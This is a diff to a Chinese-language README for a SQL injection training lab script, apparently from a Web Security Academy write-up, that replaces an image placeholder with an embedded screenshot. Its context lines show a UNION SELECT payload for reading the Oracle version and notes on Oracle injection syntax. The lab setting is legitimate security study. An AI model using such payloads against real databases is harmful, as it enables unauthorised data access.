@@ -35,7 +35,7 @@ Security-Scripts/SQLi/sqli-lab-03.py
 python sqli-lab-03.py "https://<YOUR-LAB-ID>.web-security-academy.net" "Accessories' union select banner,null from v$version-- -"
 终端输出：
 [+]SQL注入成功！成功获取Oracle数据库版本。
- ![Uploading lab3_python_success.png…]()
+<img width="2560" height="1600" alt="lab3_python_success" src="https://github.com/user-attachments/assets/17995883-1028-439a-a2bb-76fd2334fc3b" />
 5. 关键知识点与踩坑总结
 Oracle 注入必须使用 FROM dual。
 Oracle 版本查询视图是 v$version，字段是 banner。
